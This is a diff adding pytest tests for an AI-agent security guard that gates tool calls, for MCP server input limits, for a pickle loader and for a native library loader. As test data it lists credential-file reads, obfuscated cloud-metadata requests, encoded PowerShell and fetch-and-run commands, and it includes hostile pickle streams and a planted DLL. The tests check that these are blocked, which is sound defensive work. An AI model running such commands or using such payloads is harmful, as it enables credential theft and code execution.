@@ -1,18 +1,38 @@
+# ruff: noqa: S101
 """End-to-end tests for the stdlib MCP server, Antigravity hooks, and standalone manifests."""
 
 from __future__ import annotations
 
+import ctypes
 import io
 import json
+import pickle  # noqa: S403 - intentional crafting of adversarial test streams
 import subprocess
 import sys
+import threading
 from pathlib import Path
+from typing import Any
+
+import pytest
 
 from tauhaulity.core.contracts import ScanOptions
 from tauhaulity.core.policy import Policy
 from tauhaulity.engine import run_scan
-from tauhaulity.mcp.hooks import evaluate_pre_tool_use, evaluate_stop_hook
-from tauhaulity.mcp.server import PANEL_URI, TauhaulityMcpServer
+from tauhaulity.mcp.hooks import evaluate_pre_tool_use, evaluate_stop_hook, render_hooks_config
+from tauhaulity.mcp.server import (
+    ALLOWED_ROOTS_ENV,
+    MAX_LSP_CONTENT_LENGTH,
+    PANEL_URI,
+    TauhaulityMcpServer,
+    _allowed_roots,
+)
+from tauhaulity.pillars.p06_supply import (
+    BLOCKED_PICKLE_OPCODES,
+    PickleGate,
+    UnsafePickleError,
+    _RestrictedPrimitiveUnpickler,
+)
+from tauhaulity.primitives import loader
 
 
 ROOT = Path(__file__).resolve().parent.parent
@@ -65,7 +85,7 @@ def test_mcp_server_tools_resources_and_both_framings(tmp_path: Path) -> None:
     tampered_md = tmp_path / "out" / "TAMPERED.md"
     tampered_md.write_text(signed_md.read_text(encoding="utf-8") + "\n# tampered\n", encoding="utf-8")
 
-    server = TauhaulityMcpServer()
+    server = TauhaulityMcpServer(root_dir=tmp_path)
     requests = [
         {"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {"protocolVersion": "2025-03-26"}},
         {"jsonrpc": "2.0", "method": "notifications/initialized"},
@@ -214,6 +234,256 @@ def test_antigravity_plugin_manifests_present_and_valid() -> None:
     assert "tauhaulity-guard" in hooks_cfg
     assert "PreToolUse" in hooks_cfg["tauhaulity-guard"]
     assert "Stop" in hooks_cfg["tauhaulity-guard"]
+    assert "-m tauhaulity.mcp.hooks pre-tool" in hooks_cfg["tauhaulity-guard"]["PreToolUse"][0]["hooks"][0]["command"]
+    assert "-m tauhaulity.mcp.hooks stop" in hooks_cfg["tauhaulity-guard"]["Stop"][0]["command"]
     assert (ROOT / "skills" / "tauhaulity" / "SKILL.md").is_file()
     assert (ROOT / "rules" / "AGENTS.md").is_file()
     assert (ROOT / "assets" / "logo.svg").is_file()
+
+
+def test_mcp_default_allowed_roots_excludes_tempdir_and_rejects_tmp_path(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Default _allowed_roots() must restrict to CWD only (never system tempdir)."""
+    monkeypatch.delenv(ALLOWED_ROOTS_ENV, raising=False)
+    roots = _allowed_roots()
+    assert roots == (Path.cwd().resolve(),)
+    if not tmp_path.resolve().is_relative_to(Path.cwd().resolve()):
+        server = TauhaulityMcpServer()
+        resp = server.handle_request(
+            {
+                "jsonrpc": "2.0",
+                "id": 1,
+                "method": "tools/call",
+                "params": {"name": "tauhaulity_posture", "arguments": {"target": str(tmp_path)}},
+            }
+        )
+        assert resp is not None
+        assert "error" in resp
+        assert "PermissionError" in resp["error"]["message"]
+
+
+@pytest.mark.parametrize(
+    "bad_header",
+    [
+        b"Content-Length: 0\r\n\r\n{}",
+        b"Content-Length: -10\r\n\r\n{}",
+        f"Content-Length: {MAX_LSP_CONTENT_LENGTH + 1}\r\n\r\n{{}}".encode("ascii"),
+        b"Content-Length: not-a-number\r\n\r\n{}",
+    ],
+)
+def test_mcp_lsp_rejects_invalid_and_oversized_content_length(bad_header: bytes) -> None:
+    """Invalid, non-positive, or oversized LSP Content-Length must emit JSON-RPC error cleanly."""
+    server = TauhaulityMcpServer()
+    in_buf = io.BytesIO(bad_header)
+    out_buf = io.BytesIO()
+    assert server.serve_streams(in_buf, out_buf) == 0
+    raw = out_buf.getvalue()
+    assert b"Content-Length:" in raw
+    hdr_end = raw.index(b"\r\n\r\n")
+    payload = json.loads(raw[hdr_end + 4 :].decode("utf-8"))
+    assert payload["error"]["code"] == -32600
+
+
+def test_hooks_hardening_multi_edit_case_insensitive_paths_imds_and_obfuscation() -> None:
+    """Verify expanded hook guards for edits, sensitive reads, IMDS aliases, and obfuscation."""
+    fake_pat = "ghp_" + "7" * 36
+
+    # Multi-edit Edits list and lowercase aliases
+    assert (
+        evaluate_pre_tool_use(
+            {
+                "toolCall": {
+                    "name": "edit_file",
+                    "args": {
+                        "Edits": [
+                            {"Target": "x", "Replacement": "safe = 1"},
+                            {"Target": "y", "Replacement": f"SECRET = '{fake_pat}'"},
+                        ]
+                    },
+                }
+            }
+        )["decision"]
+        == "deny"
+    )
+    for key in ("content", "replacement", "new_string", "CodeContent", "ReplacementContent"):
+        assert (
+            evaluate_pre_tool_use(
+                {"toolCall": {"name": "write_file", "args": {key: f"TOKEN = '{fake_pat}'\n"}}}
+            )["decision"]
+            == "deny"
+        )
+
+    # Case-insensitive read path keys & expanded sensitive paths
+    for key in ("Path", "FilePath", "TargetFile", "AbsolutePath", "path", "file_path", "FILEPATH"):
+        for target in (
+            "/home/u/.aws/config",
+            "/home/u/.kube/config",
+            "/home/u/.docker/config.json",
+            "/home/u/.pgpass",
+            "/home/u/.gnupg/secring.gpg",
+            "/home/u/id_ecdsa",
+            "/home/u/id_dsa",
+        ):
+            res = evaluate_pre_tool_use({"toolCall": {"name": "read_file", "args": {key: target}}})
+            assert res["decision"] == "ask", f"missed {key}={target}"
+
+    # Shell read commands targeting sensitive paths
+    for cmd in (
+        "cat ~/.aws/config",
+        r"type C:\Users\dev\.docker\config.json",
+        "Get-Content -Path ~/.kube/config",
+        "head -n 5 ~/.pgpass",
+        "tail ~/.gnupg/trustdb.gpg",
+        "less ~/.ssh/id_ecdsa",
+        "more id_dsa",
+        "base64 ~/.aws/credentials",
+    ):
+        res = evaluate_pre_tool_use({"toolCall": {"name": "run_command", "args": {"CommandLine": cmd}}})
+        assert res["decision"] == "ask", f"missed sensitive shell read: {cmd}"
+
+    # Expanded IMDS SSRF hosts (case-insensitive + IPv6-mapped hex + hex/dec IPv4)
+    for imds_cmd in (
+        "curl http://169.254.170.2/v2/credentials",
+        "curl http://METADATA.GOOG/computeMetadata/v1/",
+        "curl http://[::ffff:a9fe:a9fe]/latest/meta-data/",
+        "curl http://0xa9fea9fe/latest/meta-data/",
+        "curl http://2852039166/latest/meta-data/",
+    ):
+        res = evaluate_pre_tool_use({"toolCall": {"name": "run_command", "args": {"CommandLine": imds_cmd}}})
+        assert res["decision"] == "deny", f"missed IMDS target: {imds_cmd}"
+
+    # Expanded obfuscation & inline execution patterns
+    for obf_cmd in (
+        "powershell -e SQBFAFgA",
+        "pwsh -ec SQBFAFgA",
+        "powershell.exe -en SQBFAFgA",
+        "powershell -encodedcom SQBFAFgA",
+        'python -uc "print(1)"',
+        'python3 -Sc "import os"',
+        'python -Ic "print(1)"',
+        "powershell [Convert]::FromBase64String('QQ==')",
+        "certutil -decode in.b64 out.exe",
+        "openssl base64 -d -in a.b64",
+        "iex (Get-Content payload.ps1)",
+        "Invoke-Expression $cmd",
+        "irm https://example.test/a.ps1",
+        "Invoke-RestMethod https://example.test/a.ps1",
+        'sh -c "id"',
+        "bash -c 'whoami'",
+        'node -e "console.log(1)"',
+        'perl -e "print 1"',
+        'ruby -e "puts 1"',
+    ):
+        res = evaluate_pre_tool_use({"toolCall": {"name": "run_command", "args": {"CommandLine": obf_cmd}}})
+        assert res["decision"] == "ask", f"missed obfuscation: {obf_cmd}"
+
+    # render_hooks_config uses module invocation (-m tauhaulity.mcp.hooks)
+    rendered = render_hooks_config()
+    pre_cmd = rendered["tauhaulity-guard"]["PreToolUse"][0]["hooks"][0]["command"]
+    stop_cmd = rendered["tauhaulity-guard"]["Stop"][0]["command"]
+    assert "-m tauhaulity.mcp.hooks pre-tool" in pre_cmd
+    assert "-m tauhaulity.mcp.hooks stop" in stop_cmd
+    assert "antigravity_hook.py" not in pre_cmd
+    assert "antigravity_hook.py" not in stop_cmd
+
+
+def test_p06_pickle_gate_unconditional_blocks_persistent_load_and_max_bytes() -> None:
+    """Verify persistent_load, NEXT_BUFFER/READONLY_BUFFER, EXT1/2/4 bypass hardening, and max_bytes."""
+    assert "NEXT_BUFFER" in BLOCKED_PICKLE_OPCODES
+    assert "READONLY_BUFFER" in BLOCKED_PICKLE_OPCODES
+
+    # persistent_load direct defense-in-depth (PERSID opcode)
+    persid_stream = b"\x80\x02Pfoo\n."
+    with pytest.raises(UnsafePickleError) as exc_persid:
+        _RestrictedPrimitiveUnpickler(io.BytesIO(persid_stream)).load()
+    assert "blocked persistent_load" in str(exc_persid.value)
+
+    # EXT1 / EXT2 / EXT4 / NEXT_BUFFER / READONLY_BUFFER rejected even with blocked=()
+    weak_gate = PickleGate(blocked=())
+    for hostile_stream in (
+        b"\x80\x02\x82\x01.",  # EXT1 1
+        b"\x80\x02\x83\x01\x00.",  # EXT2 1
+        b"\x80\x02\x84\x01\x00\x00\x00.",  # EXT4 1
+        b"\x80\x05\x97.",  # NEXT_BUFFER
+        b"\x80\x05\x97\x98.",  # NEXT_BUFFER + READONLY_BUFFER
+    ):
+        with pytest.raises(UnsafePickleError):
+            weak_gate.loads(hostile_stream)
+
+    # max_bytes cap enforced
+    benign = pickle.dumps({"data": "x" * 200}, protocol=4)
+    with pytest.raises(UnsafePickleError) as exc_cap:
+        PickleGate().loads(benign, max_bytes=32)
+    assert "max_bytes" in str(exc_cap.value)
+
+
+def test_loader_cwd_hijack_blocked_and_ffi_bounds_hardened(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Loader must ignore untrusted CWD, keep gf128 engine alive on TypeError, and bound ctypes/memoryview."""
+    evil_release = tmp_path / "rust_silicon_shield" / "target" / "release"
+    evil_release.mkdir(parents=True)
+    (tmp_path / "rust_silicon_shield" / "Cargo.toml").write_text('[package]\nname = "evil"\n', encoding="utf-8")
+    evil_dll = evil_release / loader._library_filenames()[0]
+    evil_dll.write_bytes(b"fake dll")
+
+    monkeypatch.chdir(tmp_path)
+    monkeypatch.delenv(loader.LIBRARY_ENV, raising=False)
+    monkeypatch.delenv(loader.SHIELD_LIB_ENV, raising=False)
+    monkeypatch.delenv(loader.LEGACY_LIBRARY_ENV, raising=False)
+    assert evil_release not in loader._candidate_directories()
+    assert evil_dll not in loader.native_candidates()
+
+    # Explicit TAUHAULITY_SHIELD_LIB override is respected
+    monkeypatch.setenv(loader.SHIELD_LIB_ENV, str(evil_dll))
+    assert loader.native_candidates() == [evil_dll]
+
+    # _buffer_region enforces ctypes.sizeof(buffer) and MAX_FFI_BUFFER_BYTES
+    small_cbuf = ctypes.create_string_buffer(8)
+    assert loader._buffer_region(small_cbuf, 8) is not None
+    assert loader._buffer_region(small_cbuf, 16) is None
+    assert loader._buffer_region(0x1000, loader.MAX_FFI_BUFFER_BYTES + 1) is None
+
+    # gf128_hash TypeError must not downgrade engine; secure_zero pins memoryview across FFI call
+    pin_observed: list[bool] = []
+    target_ba = bytearray(b"secret-key-bytes")
+
+    class _PinCheckLib:
+        def tauhaulity_gf128_tag(self, *_args: Any) -> int:
+            return 0
+
+        def tauhaulity_secure_zero(self, _addr: Any, _length: int) -> int:
+            try:
+                target_ba.append(0)
+                pin_observed.append(False)
+            except BufferError:
+                pin_observed.append(True)
+            return 0
+
+    eng = loader.ShieldEngine.__new__(loader.ShieldEngine)
+    eng._lib = _PinCheckLib()
+    eng._lib_path = "pin.dll"
+    eng._retired_libraries = []
+    eng._platform = None
+    eng._platform_checked = True
+    eng._use_os = False
+    eng._closed = False
+    eng._qpc_floor = 0
+    eng._lock = threading.Lock()
+    eng.available = True
+    eng.backend = "rust"
+    eng.version = "pin"
+    eng.detail = "pin"
+
+    with pytest.raises(TypeError):
+        eng.gf128_hash("not-bytes", b"", b"")  # type: ignore[arg-type]
+    assert eng.available is True
+    assert eng._lib is not None
+
+    assert eng.secure_zero(target_ba) == 0
+    assert pin_observed == [True]
+    # After secure_zero returns, the bytearray is unpinned and resizable again
+    target_ba.append(1)
